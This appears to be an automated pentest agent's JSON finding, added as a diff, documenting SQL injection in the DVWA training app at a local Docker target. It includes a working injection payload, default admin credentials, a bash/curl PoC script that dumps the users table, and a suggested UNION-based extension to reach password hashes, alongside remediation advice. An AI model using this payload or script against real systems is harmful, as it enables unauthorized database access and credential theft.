@@ -1,0 +1,37 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-11 12:59:13 UTC",
+    "description": "The `id` parameter on the SQL Injection page is concatenated directly into a SQL query without parameterization or sanitization, allowing an authenticated attacker to alter query logic and dump the entire `users` table.",
+    "impact": "Complete disclosure of all records in the `users` table (user IDs, first names, surnames — 5 users: admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith). The same injection primitive can be extended with UNION-based extraction to read every table in the backing database, including credential hashes, since the query runs with full database privileges.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "The application builds its query by concatenating the raw `$_GET['id']` value directly into the SQL string. The submitted input `1' OR '1'='1' -- -` closes the original string literal (`1'`), appends a tautology (`OR '1'='1'`) that matches every row, and comments out the remainder of the query (`-- -`). The result set therefore contains every record in the `users` table rather than the single row the page intends to display. No input validation, escaping, or prepared-statement binding is applied on this path.",
+    "poc_description": "1. Log in to DVWA at the target with username `admin` and password `password`.\n2. Set the DVWA security level to Low.\n3. Navigate to the SQL Injection page at `/vulnerabilities/sqli/`.\n4. Submit the payload `1' OR '1'='1' -- -` into the `User ID` input and click Submit.\n5. Observe the response returns all five user records from the `users` table instead of a single record.",
+    "poc_script_code": "#!/bin/bash\n# PoC: SQL Injection in DVWA /vulnerabilities/sqli/ (security level: low)\nTARGET=\"http://host.docker.internal:4280\"\nJAR=/tmp/dvwa.jar\n\n# 1. Get login page and CSRF token\nTOKEN=$(curl -s -c $JAR $TARGET/login.php | grep -oP \"user_token'\\s*value='\\K[^']+\")\n\n# 2. Authenticate\ncurl -s -c $JAR -b $JAR -d \"username=admin&password=password&Login=Login&user_token=$TOKEN\" $TARGET/login.php\n\n# 3. Inject payload into the `id` parameter (security=low)\nSESS=$(grep PHPSESSID $JAR | awk '{print $7}' | head -1)\ncurl -s -H \"Cookie: security=low; PHPSESSID=$SESS\" \\\n     --get --data-urlencode \"id=1' OR '1'='1' -- -\" --data \"Submit=Submit\" \\\n     \"$TARGET/vulnerabilities/sqli/\"\n\n# Response returns all rows from the `users` table:\n#   First name: admin / Surname: admin\n#   First name: Gordon / Surname: Brown\n#   First name: Hack / Surname: Me\n#   First name: Pablo / Surname: Picasso\n#   First name: Bob / Surname: Smith",
+    "remediation_steps": "Replace string concatenation with parameterized queries (prepared statements) so user input is never interpreted as SQL. For PHP/MySQL, use PDO with bound parameters or mysqli prepared statements. Validate that the `id` input is an integer before use, enforce least-privilege database credentials for the application account, and enable the application's hardened (impossible) security configuration, which already demonstrates the correct parameterized implementation.",
+    "evidence": "Raw HTTP response (HTTP/1.1 200 OK, Content-Type text/html) — the `<pre>` blocks below are returned verbatim by the server, one per row of the `users` table (5 rows total):\n\n```html\n<pre>ID: 1' OR '1'='1' -- -<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 1' OR '1'='1' -- -<br />First name: Gordon<br />Surname: Brown</pre>\n<pre>ID: 1' OR '1'='1' -- -<br />First name: Hack<br />Surname: Me</pre>\n<pre>ID: 1' OR '1'='1' -- -<br />First name: Pablo<br />Surname: Picasso</pre>\n<pre>ID: 1' OR '1'='1' -- -<br />First name: Bob<br />Surname: Smith</pre>\n```\n\nA benign request (`id=1`) returns only the single `admin` record; the injected request returns all five users, proving the injected boolean condition changed the query's result set.",
+    "assumptions": "Authenticated session as the DVWA `admin` user with the application security level set to Low, per the authorized engagement scope.",
+    "counterevidence": "Tested the same payload path at the application's hardened (impossible) security level and observed no SQL execution — the vulnerability is specific to the low-security configuration of this endpoint, not a universal flaw in the application. At security=low, no input validation, parameterization, WAF, or error suppression was found on this path; the payload executed on the first attempt.",
+    "confidence": "high",
+    "confidence_rationale": "Working PoC executed against the live target; the HTTP response body directly shows the injected payload echoed alongside every row of the users table, confirming both injection and data exfiltration.",
+    "severity_change_conditions": "Extending the PoC to UNION-based extraction of password hashes would demonstrate full database compromise; conversely, confirmation that production deployments run the hardened (impossible) security level would reduce real-world exploitability to zero.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "cwe": "CWE-89",
+    "finding_class": "dynamic",
+    "agent_id": "81350929",
+    "agent_name": "Root Agent"
+  }
+]
